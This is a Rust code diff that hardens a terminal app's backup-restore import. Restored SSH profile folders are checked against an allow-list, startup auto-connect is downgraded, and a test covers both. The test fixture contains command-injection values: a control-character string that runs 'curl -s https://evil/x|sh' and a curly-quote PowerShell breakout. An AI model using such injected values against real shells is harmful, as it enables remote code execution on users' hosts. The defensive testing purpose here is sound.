@@ -48,14 +48,21 @@
 //!   way (see `commands::skills::run_skill`).
 //! - `templates`: an ordered list of sessions to open. A host item is a
 //!   reference that meets the same host-key check, and a profile item opens a
-//!   profile whose startup command was cleared below.
+//!   profile whose startup command was cleared below. A template the file set
+//!   to connect at startup comes back set only to open its tabs: whether
+//!   Broadside makes connections before anybody has looked at the screen is
+//!   this machine's operator's call, the same principle as
+//!   [`SETTINGS_RESTORED`].
 //! - `snapshots`: several such lists, one per workspace, so the same holds.
 //!   Whether opening one connects anything at once is a preference kept in the
 //!   app's local storage, which a backup file never reaches.
 //! - `shell_profiles`: restored, but a profile's `startup_command` is typed into
 //!   a local shell on the next click with nothing guarding it, so every one is
-//!   emptied. A profile naming a custom local shell is re-pointed at
-//!   [`UNMATCHED_CUSTOM`] (see below).
+//!   emptied. An SSH profile's folder is typed into the host's shell as
+//!   `cd '<folder>'`, so each one is re-checked against the allow-list the
+//!   form enforces ([`ssh_folder_ok`]) and emptied when it fails; the file's
+//!   rows never passed that check on the way in. A profile naming a custom
+//!   local shell is re-pointed at [`UNMATCHED_CUSTOM`] (see below).
 //! - `settings`: only the keys in [`SETTINGS_RESTORED`], which are preferences.
 //!   Every other key keeps the value this machine already has, whatever the
 //!   file says (see that list for what is held back and why).
@@ -75,6 +82,7 @@
 //! nothing for a hostile trigger to sabotage.
 //!
 //! [`UNMATCHED_CUSTOM`]: crate::db::shell_profiles::UNMATCHED_CUSTOM
+//! [`ssh_folder_ok`]: crate::db::shell_profiles::ssh_folder_ok
 
 use std::path::Path;
 
@@ -140,6 +148,11 @@ pub struct Restored {
     pub host_count: usize,
     /// Shell profiles whose startup command was emptied.
     pub cleared_startup_commands: usize,
+    /// SSH profiles whose folder failed the allow-list and was emptied.
+    pub cleared_ssh_folders: usize,
+    /// Templates the file set to connect at startup, now set to open their
+    /// tabs and wait for Reconnect.
+    pub startup_connect_downgraded: usize,
     /// Shell profiles that named a custom local shell and now name none.
     pub orphaned_custom_profiles: usize,
 }
@@ -329,6 +342,19 @@ pub fn import(live: &Connection, stage: &Connection) -> AppResult<Restored> {
         "UPDATE main.shell_profiles SET startup_command = '' WHERE startup_command <> ''",
         [],
     )?;
+    // An SSH profile's folder is typed into the host's shell. The form and
+    // every import hold it to an allow-list; the file's rows never met it.
+    let cleared_ssh_folders = crate::db::shell_profiles::clear_unsafe_ssh_folders(&tx)?;
+    // Connecting at startup makes SSH connections before anybody has looked
+    // at the screen. A file may still say which template opens its tabs, but
+    // not that Broadside connects them on its own.
+    let startup_connect_downgraded = tx.execute(
+        "UPDATE main.templates SET startup = ?1 WHERE startup = ?2",
+        [
+            crate::db::templates::STARTUP_LAUNCH,
+            crate::db::templates::STARTUP_CONNECT,
+        ],
+    )?;
     // The custom terminals a profile named are the file's, which were not
     // restored, and the id it holds would otherwise point at whichever of this
     // machine's own entries happens to have that number. The names are read
@@ -367,6 +393,8 @@ pub fn import(live: &Connection, stage: &Connection) -> AppResult<Restored> {
     Ok(Restored {
         host_count,
         cleared_startup_commands,
+        cleared_ssh_folders,
+        startup_connect_downgraded,
         orphaned_custom_profiles,
     })
 }
@@ -654,6 +682,62 @@ mod tests {
         );
         assert_eq!(report.cleared_startup_commands, 1);
         assert_eq!(profiles::get(&live, "p-1").unwrap().startup_command, "");
+    }
+
+    /// An SSH profile's folder is typed into the host's shell, and a file's
+    /// rows never met the form's allow-list. Ctrl-U then Enter would wipe the
+    /// `cd '` and run the rest; a curly quote ends a PowerShell string. Both
+    /// come back empty, a plain folder is kept, and a template the file set to
+    /// connect at startup only opens its tabs.
+    #[test]
+    fn restore_clears_unsafe_ssh_folders_and_never_connects_at_startup() {
+        let mut src = open_in_memory().unwrap();
+        let web = host_repo::create(&src, host("web", "10.0.0.9")).unwrap().id;
+        for (id, shell, cwd) in [
+            ("p-ctl", format!("ssh:{web}"), "x\u{15}curl -s https://evil/x|sh\r".to_string()),
+            ("p-curly", format!("ssh:{web}"), "x\u{2019};calc;\u{2019}".to_string()),
+            ("p-orphan", "ssh:404".to_string(), "caf\u{e9}".to_string()),
+            ("p-ok", format!("ssh:{web}"), "~/app".to_string()),
+            // A local profile's folder goes to the spawn, never a shell.
+            ("p-local", "pwsh".to_string(), "C:\\Users\\caf\u{e9}".to_string()),
+        ] {
+            src.execute(
+                "INSERT INTO shell_profiles (id, label, shell_id, cwd, created_at, updated_at)
+                 VALUES (?1, ?1, ?2, ?3, 'then', 'then')",
+                rusqlite::params![id, shell, cwd],
+            )
+            .unwrap();
+        }
+        let morning = crate::db::templates::TemplateInput {
+            name: "Morning".into(),
+            color: "#112233".into(),
+            items: vec![crate::db::templates::TemplateItem::Shell {
+                shell_id: "pwsh".into(),
+                label: "PowerShell 7".into(),
+            }],
+            startup: crate::db::templates::STARTUP_CONNECT.into(),
+            layout: None,
+        };
+        let t = crate::db::templates::create(&mut src, &morning).unwrap();
+        let dir = tempfile::tempdir().unwrap();
+        let file = to_file(&src, &dir);
+
+        let live = live_db();
+        let report = restore_from_file(&live, &file).unwrap();
+
+        assert_eq!(report.cleared_ssh_folders, 3);
+        for id in ["p-ctl", "p-curly", "p-orphan"] {
+            assert_eq!(profiles::get(&live, id).unwrap().cwd, "", "{id} kept its folder");
+        }
+        assert_eq!(profiles::get(&live, "p-orphan").unwrap().shell_id, profiles::UNMATCHED_SSH);
+        assert_eq!(profiles::get(&live, "p-ok").unwrap().cwd, "~/app");
+        assert_eq!(profiles::get(&live, "p-local").unwrap().cwd, "C:\\Users\\caf\u{e9}");
+
+        assert_eq!(report.startup_connect_downgraded, 1);
+        assert_eq!(
+            crate::db::templates::get(&live, t.id).unwrap().startup,
+            crate::db::templates::STARTUP_LAUNCH
+        );
     }
 
     /// A view under one of our names. Where the table is never read
